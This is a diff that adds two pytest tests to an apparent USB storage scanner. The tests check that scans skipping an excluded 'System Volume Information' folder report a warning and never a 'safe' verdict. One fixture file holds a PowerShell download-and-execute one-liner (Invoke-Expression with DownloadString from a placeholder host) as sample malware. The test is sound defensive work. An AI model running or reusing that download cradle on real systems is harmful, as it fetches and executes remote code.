@@ -355,3 +355,50 @@ def test_storage_scan_service_async_reschedule_is_non_blocking(tmp_path: Path) -
             time.sleep(0.01)
         assert str(tmp_path).casefold() in service._volume_manifests
 
+
+def test_excluded_only_scan_with_zero_files_never_emits_safe(tmp_path: Path) -> None:
+    from usb_analyzer.core.contracts import ScanClassification
+    from usb_analyzer.storage_scanner import service as service_mod
+
+    assert ScanClassification.EXCLUDED.value not in service_mod._SAFE_AGGREGATES
+
+    svi = tmp_path / "System Volume Information"
+    svi.mkdir()
+    (svi / "evil.ps1").write_text(
+        "Invoke-Expression (New-Object Net.WebClient).DownloadString('https://example.invalid/x.ps1')",
+        encoding="utf-8",
+    )
+
+    sink = CollectingEventSink()
+    with StorageScanService(sink, max_workers=1) as service:
+        service.schedule("usb:svi_only", str(tmp_path))
+
+    completed = next(e for e in sink.events if e.event_type == "scan.completed")
+    assert completed.severity is EventSeverity.WARNING
+    assert completed.details["files_scanned"] == 0
+    assert completed.details["excluded_count"] == 1
+    assert completed.details["verdict"] == "WARNING"
+    assert completed.details["verdict"] != "SAFE"
+    assert completed.details["action_taken"] != "Verified Clean"
+    assert completed.details["scan_complete"] is False
+
+
+def test_excluded_dir_plus_clean_file_reflects_partial_coverage_not_safe(tmp_path: Path) -> None:
+    svi = tmp_path / "System Volume Information"
+    svi.mkdir()
+    (svi / "evil.ps1").write_text("Write-Output 'hidden'", encoding="utf-8")
+    (tmp_path / "readme.txt").write_text("harmless text", encoding="utf-8")
+
+    sink = CollectingEventSink()
+    with StorageScanService(sink, max_workers=1) as service:
+        service.schedule("usb:svi_plus_clean", str(tmp_path))
+
+    completed = next(e for e in sink.events if e.event_type == "scan.completed")
+    assert completed.severity is EventSeverity.WARNING
+    assert completed.details["files_scanned"] == 1
+    assert completed.details["excluded_count"] == 1
+    assert completed.details["verdict"] == "WARNING"
+    assert completed.details["action_taken"] != "Verified Clean"
+    assert "excluded" in completed.details["summary"].lower()
+
+
